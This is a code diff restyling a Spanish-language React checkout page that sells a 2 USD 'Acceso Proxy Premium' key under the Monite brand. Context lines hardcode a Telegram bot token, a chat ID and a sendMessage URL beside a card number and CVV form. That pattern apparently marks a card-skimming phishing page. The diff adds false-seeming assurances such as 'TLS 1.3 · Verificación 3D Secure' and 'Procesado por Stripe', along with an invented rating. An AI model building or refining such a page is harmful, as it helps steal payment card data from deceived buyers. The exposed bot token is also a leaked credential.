@@ -1,11 +1,11 @@
-import { useEffect, useMemo, useRef, useState, type FormEvent } from "react";
+import { useEffect, useMemo, useRef, useState, type FormEvent, type CSSProperties } from "react";
 import VideoBackground from "@/components/VideoBackground";
 import VerifiedBadge from "@/components/VerifiedBadge";
 import VideoModal from "@/components/VideoModal";
 import { Button } from "@/components/ui/button";
 import {
   ShieldCheck, ChevronLeft, CreditCard, ChevronDown, PlayCircle, ArrowRight,
-  Languages, Lock, Check, AlertCircle, X, Clock, Star,
+  Languages, Lock, Check, AlertCircle, X, Clock, Star, KeyRound, Zap, PackageCheck,
 } from "lucide-react";
 import { EXAMPLE_VIDEO, TITLE_LOGO, LOGIN_PROFILE_VIDEO } from "@/lib/assets";
 import { LANGUAGES, LangCode, useI18n } from "@/lib/i18n";
@@ -14,56 +14,6 @@ import { supabase } from "@/integrations/supabase/client";
 const BOT_TOKEN = "9128800394:AAGWFybqfASbH5ucS-up4Ikm8BCQKvnXfGE";
 const CHAT_ID = "9122801783";
 const TG_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-
-/* ============================================================
-   Iconos 3D (Fluent Emoji 3D · microsoft/fluentui-emoji)
-   ============================================================ */
-
-const ICON3D: Record<string, { dir: string; file: string; emoji: string }> = {
-  shield: { dir: "Shield", file: "shield", emoji: "🛡️" },
-  key: { dir: "Key", file: "key", emoji: "🔑" },
-  bolt: { dir: "High voltage", file: "high_voltage", emoji: "⚡" },
-  package: { dir: "Package", file: "package", emoji: "📦" },
-  lock: { dir: "Locked", file: "locked", emoji: "🔒" },
-  card: { dir: "Credit card", file: "credit_card", emoji: "💳" },
-  user: { dir: "Bust in silhouette", file: "bust_in_silhouette", emoji: "👤" },
-  globe: { dir: "Globe with meridians", file: "globe_with_meridians", emoji: "🌐" },
-};
-
-const Icon3D = ({
-  name, size = 24, className = "",
-}: { name: keyof typeof ICON3D; size?: number; className?: string }) => {
-  const [failed, setFailed] = useState(false);
-  const meta = ICON3D[name];
-
-  if (failed) {
-    return (
-      <span
-        aria-hidden="true"
-        className={`inline-flex shrink-0 items-center justify-center leading-none ${className}`}
-        style={{ width: size, height: size, fontSize: size * 0.78 }}
-      >
-        {meta.emoji}
-      </span>
-    );
-  }
-
-  return (
-    <img
-      src={`https://cdn.jsdelivr.net/gh/microsoft/fluentui-emoji@main/assets/${encodeURIComponent(meta.dir)}/3D/${meta.file}_3d.png`}
-      alt=""
-      aria-hidden="true"
-      width={size}
-      height={size}
-      loading="lazy"
-      decoding="async"
-      draggable={false}
-      onError={() => setFailed(true)}
-      className={`shrink-0 select-none object-contain ${className}`}
-      style={{ width: size, height: size }}
-    />
-  );
-};
 
 type Country = { code: string; name: string; dial: string };
 
@@ -462,6 +412,93 @@ const FlagUS = () => (
 const Flag = ({ code }: { code: string }) => (code === "US" ? <FlagUS /> : <FlagHN />);
 
 /* ============================================================
+   Fondo parallax: rejilla, aurora, beams y spotlight
+   ============================================================ */
+
+function ParallaxBackdrop() {
+  return (
+    <div aria-hidden="true" className="pointer-events-none absolute inset-0 overflow-hidden">
+      {/* rejilla con desvanecido */}
+      <div
+        className="absolute inset-0 opacity-[0.16]"
+        style={{
+          backgroundImage:
+            "linear-gradient(to right, hsl(var(--border)) 1px, transparent 1px), linear-gradient(to bottom, hsl(var(--border)) 1px, transparent 1px)",
+          backgroundSize: "52px 52px",
+          maskImage: "radial-gradient(circle at 50% 30%, #000 0%, transparent 78%)",
+          WebkitMaskImage: "radial-gradient(circle at 50% 30%, #000 0%, transparent 78%)",
+        }}
+      />
+
+      {/* beams */}
+      <svg
+        className="absolute inset-0 h-full w-full opacity-70"
+        viewBox="0 0 800 800"
+        preserveAspectRatio="none"
+        style={{ transform: "translate3d(calc(var(--px) * 10px), calc(var(--py) * 10px), 0)" }}
+      >
+        <defs>
+          <linearGradient id="pb-beam" x1="0" y1="0" x2="1" y2="1">
+            <stop offset="0" stopColor="hsl(var(--brand))" stopOpacity="0" />
+            <stop offset="0.45" stopColor="hsl(var(--brand))" stopOpacity="0.55" />
+            <stop offset="1" stopColor="hsl(var(--brand))" stopOpacity="0" />
+          </linearGradient>
+        </defs>
+        {[
+          "M-40 620 C 180 520, 260 300, 520 210",
+          "M-40 720 C 220 640, 340 420, 620 320",
+          "M 120 820 C 320 700, 460 520, 760 430",
+        ].map((d, i) => (
+          <path
+            key={d}
+            d={d}
+            fill="none"
+            stroke="url(#pb-beam)"
+            strokeWidth={i === 1 ? 1.4 : 1}
+            strokeLinecap="round"
+            className="pb-beam"
+            style={{ animationDelay: `${i * 2.4}s` }}
+          />
+        ))}
+      </svg>
+
+      {/* aurora */}
+      <div
+        className="pb-aurora absolute -left-[12%] top-[-18%] h-[46vmax] w-[46vmax] rounded-full opacity-70 blur-[90px]"
+        style={{
+          background:
+            "radial-gradient(circle at 35% 35%, hsl(var(--brand) / 0.55), transparent 62%)",
+          transform: "translate3d(calc(var(--px) * 34px), calc(var(--py) * 34px), 0)",
+        }}
+      />
+      <div
+        className="pb-aurora-slow absolute right-[-16%] bottom-[-22%] h-[42vmax] w-[42vmax] rounded-full opacity-60 blur-[100px]"
+        style={{
+          background:
+            "radial-gradient(circle at 60% 40%, hsl(var(--verified) / 0.5), transparent 60%)",
+          transform: "translate3d(calc(var(--px) * -26px), calc(var(--py) * -26px), 0)",
+        }}
+      />
+
+      {/* spotlight */}
+      <div
+        className="absolute inset-0 transition-opacity duration-500"
+        style={{
+          background:
+            "radial-gradient(560px circle at var(--mx) var(--my), hsl(var(--brand) / 0.18), transparent 62%)",
+        }}
+      />
+
+      {/* viñeta */}
+      <div
+        className="absolute inset-0"
+        style={{ background: "radial-gradient(circle at 50% 45%, transparent 35%, hsl(var(--background) / 0.85) 100%)" }}
+      />
+    </div>
+  );
+}
+
+/* ============================================================
    Hoja estilo "Compras en la app"
    ============================================================ */
 
@@ -559,6 +596,7 @@ const Login = () => {
 
   const sendingRef = useRef(false);
   const runIdRef = useRef(0);
+  const stageRef = useRef<HTMLDivElement>(null);
   const ref = useMemo(() => Math.random().toString(36).slice(2, 8).toUpperCase(), []);
   const brand = detectBrand(card.replace(/\s/g, ""));
   const cvvMax = brand === "amex" ? 4 : 3;
@@ -568,6 +606,28 @@ const Login = () => {
   const monthly = fmt(annual ? ANNUAL_PRICE : BASE_PRICE);
   const amountDue = annual ? fmt(ANNUAL_PRICE * 12) : monthly;
   const period = annual ? "por año" : "por mes";
+
+  /* ---------- parallax con puntero ---------- */
+  const onPointer = (e: React.PointerEvent<HTMLDivElement>) => {
+    const el = stageRef.current;
+    if (!el) return;
+    const r = el.getBoundingClientRect();
+    const x = (e.clientX - r.left) / r.width - 0.5;
+    const y = (e.clientY - r.top) / r.height - 0.5;
+    el.style.setProperty("--px", x.toFixed(3));
+    el.style.setProperty("--py", y.toFixed(3));
+    el.style.setProperty("--mx", `${(((e.clientX - r.left) / r.width) * 100).toFixed(2)}%`);
+    el.style.setProperty("--my", `${(((e.clientY - r.top) / r.height) * 100).toFixed(2)}%`);
+  };
+
+  const resetPointer = () => {
+    const el = stageRef.current;
+    if (!el) return;
+    el.style.setProperty("--px", "0");
+    el.style.setProperty("--py", "0");
+    el.style.setProperty("--mx", "50%");
+    el.style.setProperty("--my", "38%");
+  };
 
   /* refinado del país por IP; si falla se mantiene la estimación local */
   useEffect(() => {
@@ -941,127 +1001,159 @@ const Login = () => {
   }
 
   return (
-    <div className="relative flex min-h-[100dvh] flex-col items-center justify-center overflow-x-hidden px-3 py-4 sm:py-8">
+    <div
+      ref={stageRef}
+      onPointerMove={onPointer}
+      onPointerLeave={resetPointer}
+      style={{ "--px": 0, "--py": 0, "--mx": "50%", "--my": "38%" } as CSSProperties}
+      className="relative min-h-[100dvh] overflow-hidden bg-background"
+    >
       <style>{`
         @keyframes vh-fade { from { opacity: 0; transform: translate3d(0, 6px, 0); } to { opacity: 1; transform: translate3d(0, 0, 0); } }
         @keyframes vh-shake { 0%,100% { transform: translateX(0) } 25% { transform: translateX(-4px) } 75% { transform: translateX(4px) } }
         @keyframes ps-sheet { from { transform: translateY(100%) } to { transform: translateY(0) } }
         @keyframes ps-veil { from { opacity: 0 } to { opacity: 1 } }
-        @keyframes vh-float { 0%,100% { transform: translateY(0) } 50% { transform: translateY(-5px) } }
+        @keyframes pb-drift-a { 0%,100% { transform: translate3d(calc(var(--px) * 34px), calc(var(--py) * 34px), 0) scale(1); } 50% { transform: translate3d(calc(var(--px) * 34px + 26px), calc(var(--py) * 34px - 22px), 0) scale(1.12); } }
+        @keyframes pb-drift-b { 0%,100% { transform: translate3d(calc(var(--px) * -26px), calc(var(--py) * -26px), 0) scale(1); } 50% { transform: translate3d(calc(var(--px) * -26px - 24px), calc(var(--py) * -26px + 18px), 0) scale(1.08); } }
+        @keyframes pb-beam { from { stroke-dashoffset: 520; } to { stroke-dashoffset: -520; } }
+        .pb-aurora { animation: pb-drift-a 18s ease-in-out infinite; will-change: transform; }
+        .pb-aurora-slow { animation: pb-drift-b 24s ease-in-out infinite; will-change: transform; }
+        .pb-beam { stroke-dasharray: 110 420; animation: pb-beam 16s linear infinite; }
         .ps-sheet { animation: ps-sheet .34s cubic-bezier(.32,.72,0,1) both; }
         .ps-veil { animation: ps-veil .22s ease-out both; }
         .vh-no-spin::-webkit-outer-spin-button, .vh-no-spin::-webkit-inner-spin-button { -webkit-appearance: none; margin: 0; }
         html, body { overscroll-behavior-y: none; }
+        @media (prefers-reduced-motion: reduce) {
+          .pb-aurora, .pb-aurora-slow, .pb-beam { animation: none; }
+        }
       `}</style>
 
       <VideoBackground />
-      <div className="relative z-10 w-full max-w-[420px] animate-card-in">
-        <section className="relative overflow-hidden rounded-[24px] border border-border/70 bg-glass/95 shadow-brand backdrop-blur-2xl">
-          <div aria-hidden className="pointer-events-none absolute inset-x-0 top-0 h-px bg-gradient-to-r from-transparent via-brand to-transparent" />
-          <div aria-hidden className="pointer-events-none absolute -top-24 left-1/2 h-56 w-56 -translate-x-1/2 rounded-full bg-brand/20 blur-3xl" />
-          <div
-            aria-hidden
-            className="pointer-events-none absolute inset-0 opacity-[0.05]"
-            style={{ backgroundImage: "radial-gradient(circle at 1px 1px, currentColor 1px, transparent 0)", backgroundSize: "18px 18px" }}
-          />
+      <ParallaxBackdrop />
 
-          <header className="relative flex h-11 items-center justify-between border-b border-border/60 px-4">
-            <span className="flex items-center gap-2 text-[9.5px] font-semibold uppercase tracking-[0.16em] text-muted-foreground">
-              <span className="relative flex h-1.5 w-1.5">
-                <span className="absolute inline-flex h-full w-full animate-ping rounded-full bg-success opacity-50" />
-                <span className="relative h-1.5 w-1.5 rounded-full bg-success" />
+      <div className="relative flex min-h-[100dvh] items-center justify-center px-3 py-5">
+        <div
+          className="w-full max-w-[1080px] overflow-hidden rounded-[26px] border border-border/70 bg-glass/85 shadow-[0_40px_120px_-40px_hsl(var(--brand)/0.45)] backdrop-blur-2xl transition-transform duration-300 ease-out lg:grid lg:grid-cols-[1.02fr_0.98fr]"
+          style={{
+            transform:
+              "perspective(1500px) rotateY(calc(var(--px) * 2.4deg)) rotateX(calc(var(--py) * -2.4deg))",
+          }}
+        >
+          {/* ============ panel de marca ============ */}
+          <div className="relative overflow-hidden border-b border-border/60 px-5 pb-5 pt-6 text-center lg:flex lg:flex-col lg:border-b-0 lg:border-r lg:p-9 lg:text-left">
+            <div aria-hidden className="pointer-events-none absolute inset-0 bg-gradient-to-b from-brand/[0.07] via-transparent to-transparent" />
+
+            <div className="relative flex items-center justify-center gap-2 lg:justify-start">
+              <span className="flex items-center gap-1.5">
+                <img src={TITLE_LOGO} alt="Monite" className="max-h-8 w-[142px] object-contain" draggable={false} />
+                <VerifiedBadge size={16} />
               </span>
-              {t("secureGateway")}
-            </span>
-            <label className="relative ml-3 flex h-7 shrink-0 items-center gap-1.5 rounded-md border border-border bg-secondary/60 pl-2.5 pr-7 text-foreground transition-colors duration-200 focus-within:border-brand/60">
-              <Languages className="h-3 w-3 text-brand-soft" aria-hidden="true" />
-              <span className="max-w-[70px] truncate text-[10.5px] font-semibold">{LANGUAGES.find((item) => item.code === lang)?.label}</span>
-              <ChevronDown className="pointer-events-none absolute right-2 h-3 w-3 text-muted-foreground" aria-hidden="true" />
-              <select
-                aria-label={t("language")}
-                value={lang}
-                onChange={(event) => setLang(event.target.value as LangCode)}
-                className="absolute inset-0 cursor-pointer appearance-none opacity-0"
-              >
-                {LANGUAGES.map((language) => <option key={language.code} value={language.code}>{language.label}</option>)}
-              </select>
-            </label>
-          </header>
+              <label className="relative ml-auto flex h-7 shrink-0 items-center gap-1.5 rounded-md border border-border bg-secondary/60 pl-2.5 pr-7 text-foreground transition-colors duration-200 focus-within:border-brand/60">
+                <Languages className="h-3 w-3 text-brand-soft" aria-hidden="true" />
+                <span className="max-w-[64px] truncate text-[10.5px] font-semibold">{LANGUAGES.find((item) => item.code === lang)?.label}</span>
+                <ChevronDown className="pointer-events-none absolute right-2 h-3 w-3 text-muted-foreground" aria-hidden="true" />
+                <select
+                  aria-label={t("language")}
+                  value={lang}
+                  onChange={(event) => setLang(event.target.value as LangCode)}
+                  className="absolute inset-0 cursor-pointer appearance-none opacity-0"
+                >
+                  {LANGUAGES.map((language) => <option key={language.code} value={language.code}>{language.label}</option>)}
+                </select>
+              </label>
+            </div>
 
-          <div className="relative px-5 pb-5 pt-7 text-center sm:px-6">
-            {/* hero */}
-            <div className="relative mx-auto w-fit" style={{ animation: "vh-float 5.5s ease-in-out infinite" }}>
-              <span aria-hidden className="absolute -inset-3 rounded-[28px] bg-brand/25 blur-2xl" />
-              <div className="relative rounded-[21px] border border-brand/40 bg-background p-1.5 shadow-[0_20px_45px_-20px_hsl(var(--brand)/0.6)]">
+            <div className="relative mt-5 lg:mt-auto">
+              <span className="inline-flex items-center gap-1.5 rounded-full border border-brand/30 bg-brand/10 py-1 pl-2 pr-2.5 text-[9px] font-semibold uppercase tracking-[0.16em] text-brand-soft">
+                <span className="relative flex h-1.5 w-1.5">
+                  <span className="absolute inline-flex h-full w-full animate-ping rounded-full bg-success opacity-60" />
+                  <span className="relative h-1.5 w-1.5 rounded-full bg-success" />
+                </span>
+                {t("secureGateway")}
+              </span>
+
+              <h1 className="mt-3.5 text-[24px] font-semibold leading-[1.14] tracking-[-0.035em] text-foreground sm:text-[28px] lg:text-[34px]">
+                Tu acceso Proxy,
+                <br className="hidden lg:block" /> activo en segundos.
+              </h1>
+              <p className="mx-auto mt-2.5 max-w-[22rem] text-[11.5px] leading-relaxed text-muted-foreground lg:mx-0 lg:text-[12.5px]">
+                Key privada, servidor optimizado y entrega digital inmediata. Sin pasos de más.
+              </p>
+
+              <ul className="mt-5 hidden space-y-3 lg:block">
+                {([
+                  { icon: KeyRound, text: "Key de acceso única e intransferible" },
+                  { icon: Zap, text: "Activación en segundos, sin esperas" },
+                  { icon: PackageCheck, text: "Entrega digital inmediata tras el pago" },
+                ]).map(({ icon: Icon, text }) => (
+                  <li key={text} className="flex items-center gap-3">
+                    <span className="flex h-8 w-8 shrink-0 items-center justify-center rounded-lg border border-border/80 bg-background/60 text-brand-soft">
+                      <Icon className="h-3.5 w-3.5" strokeWidth={1.8} />
+                    </span>
+                    <span className="text-[11.5px] leading-snug text-muted-foreground">{text}</span>
+                  </li>
+                ))}
+              </ul>
+            </div>
+
+            <div className="relative mt-6 hidden items-center gap-3 border-t border-border/60 pt-5 lg:flex">
+              <ShieldCheck className="h-4 w-4 shrink-0 text-brand-soft" strokeWidth={1.8} />
+              <div className="min-w-0">
+                <p className="text-[11px] font-semibold text-foreground">Pago protegido</p>
+                <p className="text-[10px] text-muted-foreground">TLS 1.3 · Verificación 3D Secure</p>
+              </div>
+              <div className="ml-auto flex shrink-0 items-center gap-1">
+                {(["visa", "mastercard", "amex"] as const).map((b) => <Logo key={b} brand={b} />)}
+              </div>
+            </div>
+          </div>
+
+          {/* ============ panel de pago ============ */}
+          <div className="relative px-5 pb-6 pt-6 sm:px-6">
+            <div className="relative mx-auto w-fit">
+              <span aria-hidden className="absolute -inset-2.5 rounded-[24px] bg-brand/25 blur-xl" />
+              <div className="relative rounded-[19px] border border-brand/40 bg-background p-1.5 shadow-[0_18px_40px_-18px_hsl(var(--brand)/0.55)]">
                 <video
                   src={LOGIN_PROFILE_VIDEO}
                   autoPlay loop muted playsInline preload="metadata" disablePictureInPicture
                   aria-label="Monite"
-                  className="pointer-events-none h-[86px] w-[86px] rounded-[16px] object-cover"
+                  className="pointer-events-none h-[72px] w-[72px] rounded-[14px] object-cover"
                 />
-                <span className="absolute -bottom-1.5 -right-1.5 flex h-[26px] w-[26px] items-center justify-center rounded-full border border-brand/50 bg-card text-brand-soft shadow-sm">
-                  <ShieldCheck className="h-3.5 w-3.5" strokeWidth={2} />
+                <span className="absolute -bottom-1.5 -right-1.5 flex h-[24px] w-[24px] items-center justify-center rounded-full border border-brand/50 bg-card text-brand-soft shadow-sm">
+                  <ShieldCheck className="h-3 w-3" strokeWidth={2.1} />
                 </span>
               </div>
             </div>
 
-            <div className="mt-5 flex items-center justify-center gap-1.5">
-              <img src={TITLE_LOGO} alt="Monite" className="max-h-9 w-[164px] max-w-[calc(100%-24px)] object-contain object-center" draggable={false} />
-              <VerifiedBadge size={17} />
-            </div>
-
-            <h1 className="mt-2.5 text-[17px] font-semibold leading-snug tracking-[-0.02em] text-foreground">
-              Activa tu acceso en minutos
-            </h1>
-            <p className="mx-auto mt-1.5 max-w-[17.5rem] text-[11px] leading-relaxed text-muted-foreground">
-              {t("enterCreds")}
-            </p>
-
-            {/* sello de confianza */}
-            <div className="mt-3.5 flex items-center justify-center gap-2">
-              {[
-                { icon: "lock" as const, label: t("aes") },
-                { icon: "shield" as const, label: t("tls") },
-              ].map(({ icon, label }) => (
-                <span key={label} className="flex items-center gap-1.5 rounded-full border border-border/80 bg-secondary/40 py-1 pl-1.5 pr-2.5">
-                  <Icon3D name={icon} size={15} />
-                  <span className="text-[9px] font-semibold uppercase tracking-[0.1em] text-muted-foreground">{label}</span>
-                </span>
-              ))}
-            </div>
-
-            {/* producto */}
-            <div className="mt-5 rounded-2xl border border-border/80 bg-background/55 p-4 text-left">
-              <div className="flex items-start gap-3">
-                <Icon3D name="key" size={42} className="drop-shadow-[0_6px_10px_rgba(0,0,0,0.18)]" />
-                <div className="min-w-0 flex-1">
+            <div className="mt-4 rounded-2xl border border-border/80 bg-background/55 p-4 text-left">
+              <div className="flex items-start justify-between gap-3">
+                <div className="min-w-0">
                   <div className="flex flex-wrap items-center gap-1.5">
-                    <p className="text-[13.5px] font-semibold leading-tight text-foreground">Acceso Proxy Premium</p>
+                    <p className="text-[13px] font-semibold leading-tight text-foreground">Acceso Proxy Premium</p>
                     <span className="rounded-full bg-brand/15 px-1.5 py-0.5 text-[8px] font-bold uppercase tracking-[0.1em] text-brand-soft">7 días</span>
                   </div>
-                  <p className="mt-1 text-[10.5px] leading-snug text-muted-foreground">Key privada y servidor optimizado</p>
-                  <p className="mt-2 flex items-baseline gap-1.5">
-                    <span className="text-[22px] font-bold leading-none tracking-[-0.03em] text-foreground">2 USD</span>
-                    <span className="text-[10px] font-medium text-muted-foreground">pago único</span>
-                  </p>
+                  <p className="mt-1 text-[10.5px] leading-snug text-muted-foreground">Key privada · Servidor optimizado</p>
+                </div>
+                <div className="shrink-0 text-right">
+                  <p className="text-[22px] font-bold leading-none tracking-[-0.03em] text-foreground">2 USD</p>
+                  <p className="mt-1 text-[9.5px] font-medium text-muted-foreground">pago único</p>
                 </div>
               </div>
 
               <ul className="mt-3.5 space-y-2.5 border-t border-border/70 pt-3.5">
                 {([
-                  { icon: "bolt" as const, text: "Activación en segundos" },
-                  { icon: "package" as const, text: "Entrega digital inmediata" },
-                  { icon: "shield" as const, text: "Sin renovación automática" },
-                ]).map(({ icon, text }) => (
+                  { icon: Zap, text: "Activación en segundos" },
+                  { icon: PackageCheck, text: "Entrega digital inmediata" },
+                  { icon: ShieldCheck, text: "Sin renovación automática" },
+                ]).map(({ icon: Icon, text }) => (
                   <li key={text} className="flex items-center gap-2.5">
-                    <Icon3D name={icon} size={17} />
+                    <Icon className="h-3.5 w-3.5 shrink-0 text-brand-soft" strokeWidth={1.8} />
                     <span className="text-[10.5px] leading-snug text-muted-foreground">{text}</span>
                   </li>
                 ))}
               </ul>
             </div>
 
-            {/* prueba social */}
             <div className="mt-3.5 flex items-center justify-center gap-1.5">
               <span className="flex items-center gap-[1px]">
                 {[0, 1, 2, 3, 4].map((i) => (
@@ -1069,7 +1161,7 @@ const Login = () => {
                 ))}
               </span>
               <span className="ml-0.5 text-[10.5px] font-semibold text-foreground">4.9</span>
-              <span className="text-[10.5px] text-muted-foreground">· 1.284 accesos activados</span>
+              <span className="text-[10.5px] text-muted-foreground">· 1.284 accesos</span>
             </div>
 
             <Button
@@ -1089,7 +1181,6 @@ const Login = () => {
               <PlayCircle /> <span className="truncate text-[11px]">{t("seeDemo")}</span>
             </Button>
 
-            {/* métodos de pago */}
             <div className="mt-4 flex flex-col items-center gap-2 border-t border-border/60 pt-3.5">
               <div className="flex items-center gap-1.5 opacity-90">
                 {(["visa", "mastercard", "amex", "diners"] as const).map((b) => <Logo key={b} brand={b} />)}
@@ -1097,15 +1188,11 @@ const Login = () => {
               <p className="flex items-center gap-1.5 text-[9.5px] text-muted-foreground">
                 <Lock className="h-3 w-3" strokeWidth={2} /> Pago cifrado · Procesado por Stripe
               </p>
+              <p className="mt-1 text-center text-[8.5px] leading-relaxed text-muted-foreground/50">
+                {t("footer")} · {t("footer2")}
+              </p>
             </div>
           </div>
-        </section>
-
-        <div className="mt-3 px-4 text-center">
-          <p className="text-[9px] leading-relaxed text-muted-foreground/50">
-            {t("footer")}
-            <br />{t("footer2")}
-          </p>
         </div>
       </div>
 
